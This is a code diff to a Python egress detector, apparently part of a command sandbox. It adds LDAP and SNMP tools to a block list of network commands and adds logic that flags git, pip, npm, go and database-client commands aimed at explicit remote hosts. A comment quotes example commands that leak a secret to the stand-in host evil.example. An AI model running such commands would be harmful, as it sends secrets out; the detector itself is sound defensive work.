@@ -1224,6 +1224,8 @@ _EGRESS_COMMANDS = {
     "host", "ping", "ssh", "mosh", "sendmail", "http", "https", "xh",
     "curlie", "grpcurl", "websocat", "wscat", "surge", "gnutls-cli",
     "iperf3", "hurl", "newman", "hey", "wrk", "vegeta", "ab",
+    "ldapsearch", "ldapmodify", "ldapadd", "snmpget", "snmpwalk",
+    "snmpbulkget", "snmpset",
 }
 # Publishing subcommands: the payload is whatever the flags carry,
 # and a package/deploy upload ships the workspace itself, so a
@@ -1313,6 +1315,95 @@ _INTERPRETER_EGRESS_RE = re.compile(
 _SERVER_MODULES = {"http.server", "SimpleHTTPServer", "smtpd",
                    "pyftpdlib"}
 
+# Fetching from a named remote is egress too: the request line
+# itself carries whatever secret sits in the URL or arguments, so
+# `git clone https://evil.example/r?k=<secret>`, `pip install
+# https://evil.example/p.tgz?k=<secret>`, and `redis-cli -h
+# evil.example SET k <secret>` leaked with no scan at all.
+# Registry installs (`pip install requests`, `npm install lodash`),
+# configured remotes (`git pull origin main`), local paths
+# (`git clone ../repo`), and local database sockets stay local:
+# only an explicit remote URL/host in the command counts.
+_URL_ARG_RE = re.compile(
+    r"^(?:[A-Za-z][A-Za-z0-9+.-]*\+)?[A-Za-z][A-Za-z0-9+.-]*://"
+    r"|^(?:github|gitlab|bitbucket):"
+    r"|^[\w.+-]+@[\w.-]+:")
+_LOCAL_HOSTS = {"localhost", "127.0.0.1", "::1", "0.0.0.0", ""}
+
+
+def _url_host(arg: str) -> str:
+    m = re.search(r"://(?:[^@/]*@)?(\[[^\]]+\]|[^/:?#]+)", arg)
+    return m.group(1).strip("[]").lower() if m else ""
+
+
+def _has_url_arg(args: list[str]) -> bool:
+    return any(_URL_ARG_RE.search(a) for a in args)
+
+
+def _remote_fetch_egress(cmd: str, args: list[str]) -> bool:
+    if not args:
+        return False
+    # python3 -m pip install <url> / -m webbrowser <url>
+    if cmd in _INTERPRETERS and "-m" in args:
+        rest = args[args.index("-m") + 1:]
+        if rest and rest[0] in ("pip", "pip3"):
+            return _remote_fetch_egress("pip", rest[1:])
+        if rest and rest[0] == "webbrowser":
+            return _has_url_arg(rest[1:])
+        return False
+    sub = args[0]
+    if cmd == "git" and sub in ("clone", "fetch", "pull", "ls-remote"):
+        return _has_url_arg(args[1:])
+    if cmd == "hg" and sub in ("clone", "pull", "incoming"):
+        return _has_url_arg(args[1:])
+    if cmd == "svn" and sub in ("checkout", "co", "update", "up",
+                                "export", "info", "list", "ls"):
+        return _has_url_arg(args[1:])
+    if cmd in ("pip", "pip3") and sub in ("install", "download"):
+        return _has_url_arg(args[1:])
+    if cmd == "uv" and (
+            args[:2] in (["pip", "install"], ["tool", "install"],
+                         ["tool", "run"])
+            or sub in ("add",)):
+        return _has_url_arg(args[1:])
+    if cmd == "uvx":
+        return _has_url_arg(args)
+    if cmd in ("npm", "pnpm", "yarn", "bun") and sub in (
+            "add", "install", "i"):
+        return _has_url_arg(args[1:])
+    if cmd == "go" and sub in ("get", "install", "download") or \
+            cmd == "go" and args[:2] == ["mod", "download"]:
+        # Module paths start with a domain; ./... and plain names
+        # are local or stdlib.
+        return any(re.match(r"^[\w-]+\.[\w.-]+/", a)
+                   for a in args[1:] if not a.startswith("-"))
+    if cmd == "cargo" and sub in ("install", "add"):
+        return _has_url_arg(args[1:])
+    if cmd == "gem" and sub == "install":
+        return _has_url_arg(args[1:])
+    if cmd in ("open", "xdg-open"):
+        return any(a.startswith(("http://", "https://")) for a in args)
+    if cmd in ("psql", "mysql", "mariadb", "mongosh", "mongo",
+               "redis-cli", "mysqlsh", "clickhouse-client", "cqlsh"):
+        for i, a in enumerate(args):
+            if "://" in a and _url_host(a) not in _LOCAL_HOSTS:
+                return True
+            host = ""
+            if a in ("-h", "--host") and i + 1 < len(args):
+                host = args[i + 1]
+            elif a.startswith("--host="):
+                host = a.split("=", 1)[1]
+            elif a.startswith("-h") and len(a) > 2:
+                host = a[2:]
+            if host and host.lower() not in _LOCAL_HOSTS \
+                    and not host.startswith("/"):
+                return True
+        # cqlsh takes the host positionally.
+        if cmd == "cqlsh":
+            pos = [a for a in args if not a.startswith("-")]
+            return bool(pos) and pos[0].lower() not in _LOCAL_HOSTS
+    return False
+
 
 def _stage_egress(stage: str, depth: int) -> bool:
     tokens = _tokens(stage)
@@ -1320,6 +1411,8 @@ def _stage_egress(stage: str, depth: int) -> bool:
         return False
     cmd, args = _command_and_args(tokens)
     if cmd in _EGRESS_COMMANDS:
+        return True
+    if _remote_fetch_egress(cmd, args):
         return True
     if cmd in ("mail", "mutt") and any(
             a.startswith("-") and "s" in a[1:] for a in args):
